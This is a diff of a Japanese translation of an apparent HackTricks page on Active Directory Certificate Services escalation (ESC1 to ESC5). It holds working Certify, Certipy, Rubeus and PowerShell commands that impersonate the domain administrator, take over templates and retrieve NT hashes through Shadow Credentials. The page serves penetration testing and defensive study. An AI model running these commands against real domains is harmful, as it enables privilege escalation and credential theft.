@@ -1,39 +1,39 @@
-# AD CS ドメイン権限昇格
+# <span class="translation-source-anchor" id="ad-cs-domain-escalation"></span>AD CSドメイン権限昇格
 
 {{#include ../../../banners/hacktricks-training.md}}
 
 
-**これは、以下の記事の権限昇格テクニックのセクションを要約したものです。**
+**投稿の権限昇格手法に関するセクションの概要です：**
 
 - [https://specterops.io/wp-content/uploads/sites/3/2022/06/Certified_Pre-Owned.pdf](https://specterops.io/wp-content/uploads/sites/3/2022/06/Certified_Pre-Owned.pdf)<sup>[[6]](#references)</sup>
 - [https://research.ifcr.dk/certipy-4-0-esc9-esc10-bloodhound-gui-new-authentication-and-request-methods-and-more-7237d88061f7](https://research.ifcr.dk/certipy-4-0-esc9-esc10-bloodhound-gui-new-authentication-and-request-methods-and-more-7237d88061f7)<sup>[[7]](#references)</sup>
 - [https://github.com/ly4k/Certipy](https://github.com/ly4k/Certipy)
 
-## 設定ミスのある証明書テンプレート - ESC1
+## <span class="translation-source-anchor" id="misconfigured-certificate-templates---esc1"></span>誤設定された証明書テンプレート - ESC1
 
-### 説明
+### <span class="translation-source-anchor" id="explanation"></span>解説
 
-### 設定ミスのある証明書テンプレート - ESC1 の説明
+### <span class="translation-source-anchor" id="misconfigured-certificate-templates---esc1-explained"></span>誤設定された証明書テンプレート - ESC1の解説
 
-- **Enterprise CA によって、低権限ユーザーに登録権限が付与されている。**
-- **Manager approval が不要である。**
-- **認可された担当者による署名が不要である。**
-- **証明書テンプレートのセキュリティ記述子の許可範囲が広すぎるため、低権限ユーザーが登録権限を取得できる。**
-- **証明書テンプレートで、認証を可能にする EKU が定義されている。**
-  - Client Authentication (OID 1.3.6.1.5.5.7.3.2)、PKINIT Client Authentication (1.3.6.1.5.2.3.4)、Smart Card Logon (OID 1.3.6.1.4.1.311.20.2.2)、Any Purpose (OID 2.5.29.37.0)、または EKU なし (SubCA) などの Extended Key Usage (EKU) 識別子が含まれている。
-- **テンプレートで、要求者が Certificate Signing Request (CSR) に subjectAltName を含めることが許可されている。**
-  - Active Directory (AD) は、証明書に subjectAltName (SAN) が存在する場合、本人確認において SAN を優先する。そのため、CSR で SAN を指定すると、任意のユーザー（ドメイン管理者など）になりすます証明書を要求できる。要求者が SAN を指定できるかどうかは、証明書テンプレートの AD オブジェクトにある `mspki-certificate-name-flag` プロパティで示される。このプロパティはビットマスクであり、`CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT` フラグが存在すると、要求者による SAN の指定が許可される。
+- **エンタープライズCAによって、低権限ユーザーに登録権限が付与されている。**
+- **管理者の承認は不要。**
+- **権限を持つ担当者の署名は不要。**
+- **証明書テンプレートのセキュリティ記述子の権限が過剰に許可されており、低権限ユーザーが登録権限を取得できる。**
+- **証明書テンプレートでは、認証を可能にするEKUが定義されている：**
+  - Client Authentication（OID 1.3.6.1.5.5.7.3.2）、PKINIT Client Authentication（1.3.6.1.5.2.3.4）、Smart Card Logon（OID 1.3.6.1.4.1.311.20.2.2）、Any Purpose（OID 2.5.29.37.0）などの拡張キー使用法（EKU）識別子、またはEKUなし（SubCA）が含まれる。
+- **証明書テンプレートにより、要求者が証明書署名要求（CSR）にsubjectAltNameを含めることが許可されている：**
+  - Active Directory（AD）では、証明書にsubjectAltName（SAN）が存在する場合、本人確認においてSANが優先されます。つまり、CSRでSANを指定すれば、任意のユーザー（たとえばドメイン管理者）になりすますための証明書を要求できます。要求者がSANを指定できるかどうかは、証明書テンプレートのADオブジェクトにある`mspki-certificate-name-flag`プロパティで示されます。このプロパティはビットマスクであり、`CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT`フラグが存在すると、要求者によるSANの指定が許可されます。
 
 > [!CAUTION]
-> これらの設定から特定できるのは ESC1 の候補テンプレートであり、なりすまし経路が成立しているとは限りません。対象プリンシパルが、そのテンプレートを公開している CA に登録できること、CA で証明書の登録が許可されていること、発行された証明書が認証エンドポイントの強力な SID マッピング規則を満たすことを確認してください。現在のパッチ適用済み KDC は、証明書の SID が対象と一致しない場合、要求された UPN を拒否することがあります。詳しくは[Microsoft の証明書マッピングに関するガイダンス](https://support.microsoft.com/en-us/servicing/os/windows-server/2022/05/kb5014754-certificate-based-authentication-changes-on-windows-domain-controllers)を参照してください。
+> これらの設定から分かるのは、ESC1テンプレートの候補であり、なりすまし経路が完成していることではありません。対象のプリンシパルがそのテンプレートを公開しているCAに登録できること、CAへの登録が許可されていること、発行された証明書が認証エンドポイントの強力なSIDマッピング規則を満たすことを確認してください。パッチ適用済みの最新KDCでは、証明書のSIDが対象と一致しない場合、要求されたUPNが拒否されることがあります；[Microsoftの証明書マッピングに関するガイダンス](https://support.microsoft.com/en-us/servicing/os/windows-server/2022/05/kb5014754-certificate-based-authentication-changes-on-windows-domain-controllers)を参照してください。
 
-**Domain Computers** に登録権限が付与されている場合、元のユーザーが登録できなくても、準備したコンピューター ID が登録可能なことがあります。コンピューターのプリンシパルの権限は別途確認してください。証明書を要求する前に `msPKI-Minimal-Key-Size` を確認してください。4096-bit RSA キーを要求するテンプレートでは、クライアントのデフォルトである 2048-bit のキーは拒否されます。要求に対象 SID を含めることで SID の不一致に対処できるのは、CA と KDC がその証明書とマッピングを受け入れる場合に限られます。テンプレートのフラグや Enroll ACE だけでは、それが成立するとは言えません。
+**Domain Computers**に登録権限が付与されている場合、元のユーザーが登録できなくても、事前に準備したコンピューターIDが対象となることがあります。コンピューターのプリンシパルの権限は、個別に評価してください。要求を行う前に`msPKI-Minimal-Key-Size`を確認してください。テンプレートで4096ビットRSAキーが必要な場合、クライアントのデフォルトである2048ビットキーは拒否されます。要求に対象SIDを指定すればSIDの不一致に対処できる場合がありますが、それはCAとKDCが生成された証明書とマッピングを受け入れる場合に限られます。テンプレートフラグもEnroll ACEも、それだけではそのことを証明しません。
 
-この機能は、製品やデプロイメントサービスで HTTPS 証明書やホスト証明書をオンザフライで生成するため、あるいは仕組みへの理解不足から有効化されることがあります。
+この機能は、製品や展開サービスがHTTPS証明書またはホスト証明書をオンデマンドで生成できるようにするため、あるいは十分な理解がないために有効化されることがあります。
 
-このオプションを使用して証明書を作成すると警告が表示されます。一方、既存の証明書テンプレート（`CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT` が有効な `WebServer` テンプレートなど）を複製し、認証 OID を含めるよう変更した場合は警告が表示されません。<sup>[[6]](#references)</sup>
+このオプションを指定して証明書を作成すると警告が表示されますが、既存の証明書テンプレート（たとえば `WebServer` テンプレートを `CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT` が有効なテンプレート）を複製し、認証 OID を含むように変更した場合は警告が表示されないことが注記されています。<sup>[[6]](#references)</sup>
 
-### 悪用
+### <span class="translation-source-anchor" id="abuse"></span>悪用
 
 **脆弱な証明書テンプレートを見つける**には、次を実行します。
 
@@ -42,7 +42,7 @@ Certify.exe find /vulnerable
 certipy find -username john@corp.local -password Passw0rd -dc-ip 172.16.126.128
 ```
 
-**この脆弱性を悪用して管理者になりすますには**、次を実行する：
+**この脆弱性を悪用して管理者になりすます**には、次を実行します。
 
 ```bash
 # Impersonate by setting SAN to a target principal (UPN or sAMAccountName)
@@ -60,74 +60,74 @@ certipy req -username john@corp.local -password Passw0rd! -target-ip ca.corp.loc
   -template 'ESC1' -upn 'administrator@corp.local'
 ```
 
-その後、生成した**証明書を`.pfx`形式に変換**し、再び**Rubeusまたはcertipyを使って認証**できます。<sup>[[5]](#references)</sup>
+生成された**証明書を`.pfx`** 形式に変換し、再度 Rubeus または certipy を使用して**認証**できます。<sup>[[5]](#references)</sup>
 
 ```bash
 Rubeus.exe asktgt /user:localdomain /certificate:localadmin.pfx /password:password123! /ptt
 certipy auth -pfx 'administrator.pfx' -username 'administrator' -domain 'corp.local' -dc-ip 172.16.19.100
 ```
 
-Windowsのバイナリ「Certreq.exe」と「Certutil.exe」を使用してPFXを生成できます：https://gist.github.com/b4cktr4ck2/95a9b908e57460d9958e8238f85ef8ee
+Windows バイナリの「Certreq.exe」と「Certutil.exe」を使用して PFX を生成できます。https://gist.github.com/b4cktr4ck2/95a9b908e57460d9958e8238f85ef8ee
 
-AD Forestの構成スキーマ内にある証明書テンプレートのうち、承認や署名が不要で、Client AuthenticationまたはSmart Card LogonのEKUを持ち、`CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT`フラグが有効になっているものは、次のLDAPクエリを実行して列挙できます：
+AD フォレストの構成スキーマ内にある証明書テンプレートのうち、承認や署名が不要で、クライアント認証またはスマートカードログオンの EKU を持ち、`CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT` フラグが有効なものは、次の LDAP クエリを実行することで列挙できます。
 
 ```
 (&(objectclass=pkicertificatetemplate)(!(mspki-enrollmentflag:1.2.840.113556.1.4.804:=2))(|(mspki-ra-signature=0)(!(mspki-rasignature=*)))(|(pkiextendedkeyusage=1.3.6.1.4.1.311.20.2.2)(pkiextendedkeyusage=1.3.6.1.5.5.7.3.2)(pkiextendedkeyusage=1.3.6.1.5.2.3.4)(pkiextendedkeyusage=2.5.29.37.0)(!(pkiextendedkeyusage=*)))(mspkicertificate-name-flag:1.2.840.113556.1.4.804:=1))
 ```
 
-## Misconfigured Certificate Templates - ESC2
+## <span class="translation-source-anchor" id="misconfigured-certificate-templates---esc2"></span>設定に問題のある証明書テンプレート - ESC2
 
-### Explanation
+### <span class="translation-source-anchor" id="explanation-1"></span>解説
 
-2つ目の悪用シナリオは、最初のシナリオの変形です。
+2つ目の悪用シナリオは、1つ目のシナリオの変形です。
 
-1. Enterprise CAによって、低い権限のユーザーに登録権限が付与されている。
-2. Manager approvalの要件が無効になっている。
-3. Authorized signaturesの要件が省略されている。
-4. Certificate templateの過度に許容的なセキュリティ記述子により、低い権限のユーザーに証明書の登録権限が付与されている。
-5. **Certificate templateにAny Purpose EKUまたはEKUなしが設定されている。**
+1. エンタープライズ CA によって、低い権限を持つユーザーに登録権限が付与されている。
+2. 管理者の承認要件が無効になっている。
+3. 許可された署名の要件が省略されている。
+4. 証明書テンプレートのセキュリティ記述子のアクセス許可が過剰で、低い権限を持つユーザーに証明書の登録権限が付与されている。
+5. **証明書テンプレートに Any Purpose EKU が含まれるか、EKU が設定されていない。**
 
-**Any Purpose EKU**を使用すると、攻撃者はクライアント認証、サーバー認証、コード署名など、**あらゆる目的**で証明書を取得できます。このシナリオの悪用には、**ESC3で使用したものと同じ手法**を利用できます。
+**Any Purpose EKU** を使うと、攻撃者はクライアント認証、サーバー認証、コード署名など、**あらゆる目的**の証明書を取得できます。このシナリオの悪用には、**ESC3 で使われる手法**を使用できます。
 
-下位CA証明書として機能する**EKUなしの証明書**は、**あらゆる目的**で悪用でき、**新しい証明書への署名にも使用できます**。したがって、攻撃者は下位CA証明書を利用して、新しい証明書に任意のEKUやフィールドを指定できます。
+**EKU が設定されていない**証明書は下位 CA 証明書として機能し、**あらゆる目的**に悪用できるほか、**新しい証明書への署名にも使用できます**。したがって、攻撃者は下位 CA 証明書を利用して、新しい証明書に任意の EKU やフィールドを指定できます。
 
-ただし、下位CAが**`NTAuthCertificates`**オブジェクトから信頼されていない場合（これがデフォルト設定です）、**ドメイン認証**用に作成した新しい証明書は機能しません。それでも攻撃者は、**任意のEKU**と任意の証明書値を持つ**新しい証明書を作成**できます。これらはさまざまな目的（コード署名、サーバー認証など）で**悪用**される可能性があり、SAML、AD FS、IPSecなど、ネットワーク内の他のアプリケーションに重大な影響を及ぼすおそれがあります。<sup>[[6]](#references)</sup>
+ただし、下位 CA が既定の設定である **`NTAuthCertificates`** オブジェクトによって信頼されていない場合、**ドメイン認証**用に作成した新しい証明書は機能しません。それでも、攻撃者は**任意の EKU**と任意の証明書値を持つ新しい証明書を作成できます。これらは幅広い目的（コード署名、サーバー認証など）に**悪用**される可能性があり、SAML、AD FS、IPSec など、ネットワーク内の他のアプリケーションにも重大な影響を及ぼす可能性があります。<sup>[[6]](#references)</sup>
 
-AD Forestの構成スキーマ内でこのシナリオに該当するテンプレートを列挙するには、次のLDAPクエリを実行できます。
+AD フォレストの構成スキーマ内でこのシナリオに該当するテンプレートを列挙するには、次の LDAP クエリを実行します。
 
 ```
 (&(objectclass=pkicertificatetemplate)(!(mspki-enrollmentflag:1.2.840.113556.1.4.804:=2))(|(mspki-ra-signature=0)(!(mspki-rasignature=*)))(|(pkiextendedkeyusage=2.5.29.37.0)(!(pkiextendedkeyusage=*))))
 ```
 
-## 誤設定された Enrollment Agent テンプレート - ESC3
+## <span class="translation-source-anchor" id="misconfigured-enrolment-agent-templates---esc3"></span>設定に問題のある登録エージェントテンプレート - ESC3
 
-### 説明
+### <span class="translation-source-anchor" id="explanation-2"></span>解説
 
-このシナリオは最初と2番目のシナリオに似ていますが、**異なる EKU**（Certificate Request Agent）と**2つの異なるテンプレート**（そのため、要件も2セット）を**悪用**します。
+最初と2番目のシナリオに似ていますが、**悪用**するのは、**異なるEKU**（Certificate Request Agent）と**異なるテンプレート2つ**です（したがって、要件のセットが2つあります）。
 
-**Certificate Request Agent EKU**（OID 1.3.6.1.4.1.311.20.2.1）は、Microsoft のドキュメントでは **Enrollment Agent** と呼ばれ、プリンシパルが別のユーザーに代わって**証明書**を**登録**できるようにします。
+**Certificate Request Agent EKU**（OID 1.3.6.1.4.1.311.20.2.1）は、Microsoft のドキュメントでは**Enrollment Agent**として知られており、プリンシパルが**別のユーザーに代わって** **証明書**を**登録**できるようにします。
 
-**「enrollment agent」**はこのような**テンプレート**に登録し、取得した**証明書を使って、別のユーザーに代わって CSR に共同署名します**。その後、**共同署名済み CSR**を CA に**送信**し、「代理登録」を**許可する**テンプレートに登録すると、CA は**「別の」ユーザーに属する証明書**を返します。<sup>[[6]](#references)</sup>
+**「Enrollment Agent」** はそのような**テンプレート**で登録し、取得した**証明書を使って、別のユーザーに代わり CSR に共同署名します**。次に、**共同署名済みの CSR**を CA に**送信**し、**「代理登録」を許可する** **テンプレート**で登録して、CA は **「別の」ユーザーに属する証明書**を返します。<sup>[[6]](#references)</sup>
 
-**要件 1：**
+**要件 1:**
 
-- Enterprise CA により、低権限ユーザーに登録権限が付与されている。
-- マネージャーの承認が不要である。
-- 承認済み署名が不要である。
-- 証明書テンプレートのセキュリティ記述子が過度に寛容で、低権限ユーザーに登録権限が付与されている。
-- 証明書テンプレートに Certificate Request Agent EKU が含まれており、他のプリンシパルに代わって他の証明書テンプレートを要求できる。
+- Enterprise CA が、低権限ユーザーに登録権限を付与している。
+- マネージャーの承認要件が省略されている。
+- 承認済み署名の要件がない。
+- 証明書テンプレートのセキュリティ記述子の許可範囲が広すぎて、低権限ユーザーに登録権限を付与している。
+- 証明書テンプレートに Certificate Request Agent EKU が含まれており、他のプリンシパルに代わって別の証明書テンプレートを要求できる。
 
-**要件 2：**
+**要件 2:**
 
-- Enterprise CA により、低権限ユーザーに登録権限が付与されている。
-- マネージャーの承認を回避できる。
-- バージョン 1 のターゲットテンプレートでは、新しい詳細な発行ポリシー制御がなくても Enrollment Agent を受け入れる場合があります。バージョン 2 以降では、バージョンだけを理由にテンプレートを除外せず、アプリケーションポリシーの発行要件と承認済み署名を確認してください。
-- 証明書テンプレートで定義された EKU により、ドメイン認証が可能である。
-- CA で Enrollment Agent の制限が適用されていない。
+- Enterprise CA が、低権限ユーザーに登録権限を付与している。
+- マネージャーの承認が回避されている。
+- バージョン 1 の対象テンプレートでは、新しい詳細な発行ポリシー制御がなくても Enrollment Agent を受け入れる場合があります。バージョン 2 以降では、バージョンだけを理由にテンプレートを除外するのではなく、アプリケーションポリシーの発行要件と承認済み署名を評価してください。
+- 証明書テンプレートで定義された EKU によって、ドメイン認証が可能になる。
+- Enrollment Agent に対する制限が CA で適用されていない。
 
-ターゲットテンプレートは、選択した CA によって公開され、ターゲットアカウントに登録が許可されており、想定するドメイン認証の用途に対応している必要もあります。そのアカウントに必要な subject/SAN 属性があるか確認してください。たとえば、AD から subject のメールアドレスを設定するテンプレートでは、必要な `mail` 値がないアカウントに証明書を発行できません。Agent 証明書だけでは、これらのターゲットテンプレート要件を満たしません。
+対象テンプレートは、選択した CA によって公開され、対象アカウントの登録を許可し、意図したドメイン認証用途に対応している必要もあります。そのアカウントに必要な subject/SAN 属性を確認してください。たとえば、AD から subject のメールアドレスを設定するテンプレートでは、必要な `mail` 値を持たないアカウントには発行できません。Agent 証明書だけでは、これらの対象テンプレートの条件を満たしません。
 
-### 悪用
+### <span class="translation-source-anchor" id="abuse-1"></span>悪用
 
 このシナリオの悪用には、[**Certify**](https://github.com/GhostPack/Certify) または [**Certipy**](https://github.com/ly4k/Certipy) を使用できます。<sup>[[4]](#references)</sup>
 
@@ -145,13 +145,13 @@ certipy req -username john@corp.local -password Pass0rd! -target-ip ca.corp.loca
 Rubeu.exe asktgt /user:CORP\itadmin /certificate:itadminenrollment.pfx /password:asdf
 ```
 
-**enrollment agent certificate**の**取得**を許可される**ユーザー**、enrollment **agent**による登録が許可されるテンプレート、およびenrollment agentが代理で操作できる**アカウント**は、enterprise CAによって制限できます。これは、`certsrc.msc` **snap-in**を開き、**CAを右クリック**して**Properties**をクリックし、「Enrollment Agents」タブに**移動**することで設定できます。
+Enterprise CA によって、**Enrollment Agent 証明書を** **取得できる** **ユーザー**、Enrollment **Agent** の登録が許可されるテンプレート、および Enrollment Agent が代理で操作できる**アカウント**を制限できます。これは、`certsrc.msc` の **スナップイン**を開き、**CAを右クリック**し、**［プロパティ］をクリック**してから、**［Enrollment Agents］タブ**に移動することで実現できます。
 
-ただし、CAの**デフォルト**設定は「**Do not restrict enrollment agents**」です。管理者がenrollment agentの制限を有効にして「Restrict enrollment agents」に設定した場合でも、デフォルトの構成は依然として非常に寛容です。これにより、**Everyone**がすべてのテンプレートで、誰にでもなりすまして登録できます。
+ただし、CAの**既定**設定は「**Enrollment Agentsを制限しない**」となっています。管理者がEnrollment Agentsの制限を有効にして「Enrollment Agentsを制限する」に設定しても、既定の構成は依然として非常に寛容です。これにより、**Everyone**が、誰としてでもすべてのテンプレートへの登録を許可されます。
 
-### Certi-Bhaiを使ったWindows専用のPowerShell PoC
+### <span class="translation-source-anchor" id="windows-only-powershell-pocs-with-certi-bhai"></span>Certi-BhaiによるWindows専用PowerShell PoC
 
-[**Certi-Bhai**](https://github.com/incredibleindishell/Certi-Bhai)は、CertifyやCertipyを使わずにESC1およびESC2/ESC3を実行します。スクリプトは`X509Enrollment` COM APIでエクスポート可能な2048ビットRSAキーを作成し、PKCS#10リクエストを構築して、LDAP経由で最初の`pKIEnrollmentService`を検出します。その後、`CertificateAuthority.Request`経由でリクエストを送信し、応答を`Cert:\CurrentUser\My`にインストールして、Base64エンコードされたPFXをエクスポートします。ESC1スクリプトは攻撃者が選択したUPN SAN（`XCN_CERT_ALT_NAME_USER_PRINCIPLE_NAME`、値`0xb`）を追加します。一方、ESC2/ESC3スクリプトは、最初の証明書を使って代理申請用のPKCS#7リクエストに署名します。<sup>[[27]](#references)</sup>
+[**Certi-Bhai**](https://github.com/incredibleindishell/Certi-Bhai)は、CertifyやCertipyを使わずにESC1とESC2/ESC3を実行します。スクリプトは、`X509Enrollment` COM APIでエクスポート可能な2048ビットRSAキーを作成し、PKCS#10要求を構築して、LDAP経由で最初の`pKIEnrollmentService`を検出し、`CertificateAuthority.Request`を通じて送信し、応答を`Cert:\CurrentUser\My`にインストールし、Base64エンコードされたPFXをエクスポートします。ESC1スクリプトは、攻撃者が選択したUPN SAN（`XCN_CERT_ALT_NAME_USER_PRINCIPLE_NAME`、値`0xb`）を追加します。一方、ESC2/ESC3スクリプトは、最初の証明書を使って代理要求のPKCS#7に署名します。<sup>[[27]](#references)</sup>
 
 ```powershell
 # ESC1: supply the identity in the subject and UPN SAN
@@ -163,54 +163,54 @@ Rubeu.exe asktgt /user:CORP\itadmin /certificate:itadminenrollment.pfx /password
   -target_user "administrator" -domain "CORP" -pfxPass "PfxPass!"
 ```
 
-スクリプトは、Rubeus ですぐに使用できるよう、秘密鍵を含む **PFX** の Base64 を出力します。[Convert]::ToBase64String($cert.RawData) に置き換えないでください。`RawData` がエンコードするのは公開証明書のみであり、PKINIT request に署名できません。<sup>[[5]](#references)[[27]](#references)</sup>
+スクリプトは、秘密キーを含む**PFX**のBase64を出力するため、Rubeusで直接使用できます。`[Convert]::ToBase64String($cert.RawData)`に置き換えないでください。`RawData`は公開証明書のみをエンコードするため、PKINIT要求に署名できません。<sup>[[5]](#references)[[27]](#references)</sup>
 
 ```powershell
 Rubeus.exe asktgt /user:administrator /certificate:<BASE64_PFX> /password:PfxPass! /nowrap
 ```
 
-## 脆弱な証明書テンプレートのアクセス制御 - ESC4
+## <span class="translation-source-anchor" id="vulnerable-certificate-template-access-control---esc4"></span>脆弱な証明書テンプレートのアクセス制御 - ESC4
 
-### **説明**
+### <span class="translation-source-anchor" id="explanation-3"></span>**説明**
 
-**証明書テンプレート**上の**security descriptor**は、特定の**AD principal**がテンプレートに対して持つ**権限**を定義します。
+**証明書テンプレート**の**セキュリティ記述子**は、特定の**ADプリンシパル**がテンプレートに対して持つ**アクセス許可**を定義します。
 
-**攻撃者**がテンプレートを**変更**し、**前のセクション**で説明した**悪用可能な設定ミス**を導入するために必要な**権限**を持っている場合、権限昇格が可能になることがあります。
+**攻撃者**が、**以前のセクションで概説されている** **悪用可能な設定ミス**を導入するために、**テンプレート**を**変更**する**権限**を有している場合、**前のセクション**で説明した場合、権限昇格が促進される可能性があります。
 
-証明書テンプレートに適用される主な権限は次のとおりです。<sup>[[6]](#references)</sup>
+証明書テンプレートに適用される主なアクセス許可は次のとおりです。<sup>[[6]](#references)</sup>
 
-- **Owner:** オブジェクトに対する暗黙的な制御権を付与し、任意の属性を変更できます。
-- **FullControl:** 任意の属性を変更する機能を含め、オブジェクトに対する完全な権限を付与します。
-- **WriteOwner:** オブジェクトの所有者を、攻撃者が制御するprincipalに変更できます。
-- **WriteDacl:** アクセス制御を変更でき、攻撃者にFullControlを付与できる可能性があります。
-- **WriteProperty:** オブジェクトの任意のプロパティを編集できます。
+- **Owner：** オブジェクトに対する暗黙的な制御を付与し、任意の属性を変更できるようにします。
+- **FullControl：** 任意の属性を変更する機能を含め、オブジェクトに対する完全な権限を付与します。
+- **WriteOwner：** 攻撃者が制御するプリンシパルに、オブジェクトの所有者を変更できます。
+- **WriteDacl：** アクセス制御を変更でき、攻撃者にFullControlを付与する可能性があります。
+- **WriteProperty：** 任意のオブジェクトプロパティを編集する権限を付与します。
 
-`CN=Certificate Templates,CN=Public Key Services,CN=Services,...`コンテナのDACLも確認してください。[`pKICertificateTemplate`クラス](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-adsc/db4b45f7-e57a-4ae1-9b8f-1b107b69d98c)に適用される`CreateChild` ACE、または広範なFullControlは、新しいテンプレートオブジェクトを作成できる可能性があります。[Microsoftのドキュメント](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-wcce/9279abb2-3dfa-4631-845c-43c187ac4b44)によると、このコンテナにはこれらのテンプレートオブジェクトが格納されています。作成が有効かどうか判断する前に、該当するdeny ACEと継承設定を確認してください。テンプレートを作成しただけでは証明書は発行されません。CAによる公開、要求するprincipalの登録権限、そして認証エンドポイントで証明書が意図したidentityにマッピングされることが必要です。
+`CN=Certificate Templates,CN=Public Key Services,CN=Services,...`コンテナーのDACLも確認してください。該当する`CreateChild` ACEが[`pKICertificateTemplate`クラス](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-adsc/db4b45f7-e57a-4ae1-9b8f-1b107b69d98c)にスコープされている場合、または広範なフルコントロールがある場合、新しいテンプレートオブジェクトを作成できる可能性があります。[Microsoftの文書](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-wcce/9279abb2-3dfa-4631-845c-43c187ac4b44)によると、このコンテナーにはこれらのテンプレートオブジェクトが格納されています。作成が有効かどうかを判断する前に、該当する拒否ACEと継承を確認してください。テンプレートを作成しただけでは、証明書は発行されません。CA がそのテンプレートを公開し、申請者に登録権限があり、認証エンドポイントで証明書が意図した ID にマッピングされる必要があります。
 
-### 悪用
+### <span class="translation-source-anchor" id="abuse-2"></span>悪用
 
-テンプレートやその他のPKIオブジェクトに対する編集権限を持つprincipalを特定するには、Certifyで列挙します。
+テンプレートやその他の PKI オブジェクトに対する編集権限を持つプリンシパルを特定するには、Certify で列挙します:
 
 ```bash
 Certify.exe find /showAllPermissions
 Certify.exe pkiobjects /domain:corp.local /showAdmins
 ```
 
-前の例のようなprivesc：
+前の例と同様の権限昇格の例:
 
 <figure><img src="../../../images/image (814).png" alt=""><figcaption></figcaption></figure>
 
-ESC4は、ユーザーが証明書テンプレートに対する書き込み権限を持っている状態です。たとえば、証明書テンプレートの設定を上書きして、ESC1に脆弱なテンプレートにすることで悪用できます。
+ESC4 は、ユーザーが証明書テンプレートに対する書き込み権限を持つ状態です。たとえば、証明書テンプレートの設定を上書きして、ESC1 に脆弱なテンプレートにすることで悪用できます。
 
-すでに申請者がサブジェクトを指定できるテンプレートでも、用途がServer Authenticationのみの場合、それだけではユーザーログオン用テンプレートではありません。テンプレートを実質的に制御できる権限があれば、攻撃者は証明書を要求する前に認証EKUやアプリケーションポリシーを変更できます。[MicrosoftはSmartcard Logon EKUのサインイン用途について説明しています](https://learn.microsoft.com/en-us/windows-server/identity/ad-cs/certificate-template-concepts)。CAが変更後のテンプレートを公開していること、申請者が登録できること、承認や署名の要件を満たしていること、発行された証明書が意図したアカウントにマッピングされることを確認してください。特に、[Full Enforcementが有効なパッチ適用済みドメインコントローラー](https://support.microsoft.com/en-us/servicing/os/windows-server/2022/05/kb5014754-certificate-based-authentication-changes-on-windows-domain-controllers)は、強固なマッピングのない証明書を拒否します。要求にターゲットのUPNを追加しても、この要件は回避できません。
+登録者によるサブジェクトの指定を許可していても、用途がサーバー認証のみのテンプレートは、それだけではユーザーログオン用のテンプレートではありません。テンプレートを実質的に制御できる権限があれば、攻撃者は証明書を要求する前に、認証用 EKU やアプリケーションポリシーを変更できます。; [Microsoft は、Smartcard Logon EKU のサインイン用途について説明しています](https://learn.microsoft.com/en-us/windows-server/identity/ad-cs/certificate-template-concepts). CA が変更後のテンプレートを公開していること、申請者が登録できること、承認や署名の要件が満たされていること、そして発行された証明書が意図したアカウントにマッピングされることを確認してください。特に、[Full Enforcement が適用されたパッチ済みドメインコントローラー](https://support.microsoft.com/en-us/servicing/os/windows-server/2022/05/kb5014754-certificate-based-authentication-changes-on-windows-domain-controllers)は、強固なマッピングのない証明書を拒否します。; 要求に対象の UPN を追加しても、この要件は回避できません。
 
-上のパスで確認できるように、これらの権限を持つのは`JOHNPC`だけですが、ユーザー`JOHN`には`JOHNPC`への新しい`AddKeyCredentialLink`エッジがあります。この手法は証明書に関連しているため、この攻撃も実装しました。これは[Shadow Credentials](https://posts.specterops.io/shadow-credentials-abusing-key-trust-account-mapping-for-takeover-8ee1a53566ab)として知られています。<sup>[[8]](#references)</sup>以下は、被害者のNT hashを取得するCertipyの`shadow auto`コマンドの短いプレビューです。
+上のパスからわかるように、これらの権限を持つのは`JOHNPC`だけですが、ユーザー`JOHN`には`JOHNPC`への新しい`AddKeyCredentialLink`エッジがあります。この手法は証明書に関連するため、この攻撃も実装しました。それは [Shadow Credentials](https://posts.specterops.io/shadow-credentials-abusing-key-trust-account-mapping-for-takeover-8ee1a53566ab)として知られています。<sup>[[8]](#references)</sup>ここでは、被害者の NT ハッシュを取得する Certipy の`shadow auto`コマンドを少しだけ紹介します。
 
 ```bash
 certipy shadow auto 'corp.local/john:Passw0rd!@dc.corp.local' -account 'johnpc'
 ```
 
-**Certipy** は、単一のコマンドで証明書テンプレートの設定を上書きできます。**デフォルト**では、Certipy は設定を上書きして **ESC1 に対して脆弱な状態**にします。また、**`-save-old` パラメータを指定して古い設定を保存**することもできます。これは攻撃後に設定を**復元**する際に役立ちます。
+**Certipy**では、1 つのコマンドで証明書テンプレートの設定を上書きできます。**デフォルト**では、Certipy は設定を**上書き**し、**ESC1 に脆弱な状態**にします。古い設定を保存するには、**`-save-old`パラメーターを指定することもできます**。これは、攻撃後に設定を**復元**する際に役立ちます。
 
 ```bash
 # Make template vuln to ESC1
@@ -223,41 +223,41 @@ certipy req -username john@corp.local -password Passw0rd -ca corp-DC-CA -target 
 certipy template -username john@corp.local -password Passw0rd -template ESC4-Test -configuration ESC4-Test.json
 ```
 
-## 脆弱な PKI オブジェクトのアクセス制御 - ESC5
+## <span class="translation-source-anchor" id="vulnerable-pki-object-access-control---esc5"></span>脆弱な PKI オブジェクトのアクセス制御 - ESC5
 
-### 説明
+### <span class="translation-source-anchor" id="explanation-4"></span>解説
 
-証明書テンプレートや認証局以外の複数のオブジェクトも含む、ACL ベースの広範な相互接続関係は、AD CS システム全体のセキュリティに影響を及ぼす可能性があります。セキュリティに大きく影響するこれらのオブジェクトには、次のものがあります。
+証明書テンプレートや認証局以外の複数のオブジェクトも含む、ACL に基づく相互接続された関係の広範なネットワークは、AD CS システム全体のセキュリティに影響を及ぼす可能性があります。セキュリティに大きな影響を与え得るオブジェクトには、次のものがあります:
 
-- S4U2Self や S4U2Proxy などの手法で侵害される可能性がある、CA サーバーの AD コンピューターオブジェクト。
+- S4U2Self や S4U2Proxy などの仕組みによって侵害される可能性がある、CA サーバーの AD コンピューターオブジェクト。
 - CA サーバーの RPC/DCOM サーバー。
-- 特定のコンテナーパス `CN=Public Key Services,CN=Services,CN=Configuration,DC=<DOMAIN>,DC=<COM>` 内にある、すべての子孫 AD オブジェクトまたはコンテナー。このパスには、Certificate Templates コンテナー、Certification Authorities コンテナー、NTAuthCertificates オブジェクト、Enrollment Services Container などのコンテナーやオブジェクトが含まれますが、これらに限定されません。
